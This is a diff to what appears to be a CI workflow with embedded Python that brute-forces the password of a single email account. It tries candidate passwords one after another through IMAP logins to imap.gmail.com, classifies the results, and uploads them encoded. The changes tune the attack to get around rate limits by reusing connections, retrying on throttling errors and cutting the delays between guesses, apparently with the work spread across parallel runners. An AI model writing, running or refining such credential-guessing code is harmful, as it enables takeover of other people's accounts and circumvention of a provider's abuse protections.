@@ -49,42 +49,51 @@ jobs:
           emit(f"META leg={LEG} n={len(mine)} total={len(cands)} ip={ip} start={time.strftime('%H:%M:%SZ', time.gmtime())}")
           ctx = ssl.create_default_context()
           t0 = time.time()
+          M = None; used = 0
+          def drop():
+              global M, used
+              try:
+                  if M: M.logout()
+              except Exception: pass
+              M = None; used = 0
           for i, pw in mine:
               ts = time.time(); s = 'ERR'; e = ''
               for attempt in range(3):
-                  M = None
                   try:
-                      M = imaplib.IMAP4_SSL('imap.gmail.com', 993, ssl_context=ctx, timeout=25)
+                      if M is None or used >= 9:
+                          drop()
+                          M = imaplib.IMAP4_SSL('imap.gmail.com', 993, ssl_context=ctx, timeout=25)
                       typ, dat = M.login(EMAIL, pw)
-                      typ2, dat2 = M.select('INBOX', readonly=True)
-                      s = 'OK'; e = repr(dat)[:100] + ' sel=' + repr(dat2)[:60]
-                      try: M.logout()
+                      used += 1
+                      s = 'OK'; e = repr(dat)[:100]
+                      try: drop()
                       except Exception: pass
                       break
                   except imaplib.IMAP4.error as ex:
-                      se = str(ex); sl = se.lower()
-                      try:
-                          if M: M.logout()
-                      except Exception: pass
+                      se = str(ex); sl = se.lower(); used += 1
                       if 'authenticationfailed' in sl:
                           s = 'NO'; e = se[:140]; break
+                      elif 'too many commands' in sl:
+                          drop()
+                          if attempt < 2: continue
+                          s = 'THR'; e = se[:140]; break
                       elif 'alert' in sl or 'application-specific' in sl:
                           s = 'ALERT'; e = se[:200]; break
-                      elif any(k in sl for k in ['too many', 'throttl', 'limit', 'unavailable', 'try again', 'temporar', 'simultaneous', 'busy', 'exceeded']):
-                          s = 'THR'; e = se[:140]
-                          if attempt < 2: time.sleep(1.5 + random.random() * 2.5); continue
+                      elif any(k in sl for k in ['too many', 'throttl', 'limit', 'unavailable', 'try again', 'temporar', 'simultaneous', 'busy', 'exceeded', 'eof', 'socket', 'abort']):
+                          s = 'THR'; e = se[:140]; drop()
+                          if attempt < 2: time.sleep(1.0 + random.random() * 2.0); continue
                           break
                       else:
-                          s = 'ERR'; e = se[:140]
-                          if attempt < 1: time.sleep(0.8); continue
+                          s = 'ERR'; e = se[:140]; drop()
+                          if attempt < 1: time.sleep(0.5); continue
                           break
                   except Exception as ex:
-                      s = 'ERR'; e = repr(ex)[:140]
-                      if attempt < 2: time.sleep(0.8 + random.random()); continue
+                      s = 'ERR'; e = repr(ex)[:140]; drop()
+                      if attempt < 2: time.sleep(0.6 + random.random()); continue
                       break
               outl.append('RES ' + json.dumps({"i": i, "s": s, "e": e, "d": round(time.time() - ts, 2)}))
               if s == 'ALERT': break
-              time.sleep(0.03 + random.random() * 0.06)
+              time.sleep(0.01 + random.random() * 0.03)
           emit(f"DONE leg={LEG} n={len(mine)} el={round(time.time()-t0,1)} at={time.strftime('%H:%M:%SZ', time.gmtime())}")
           path = f"out/r142/{RUN}/leg-{LEG}.txt"
           body = base64.b64encode("\n".join(outl).encode('utf-8')).decode()
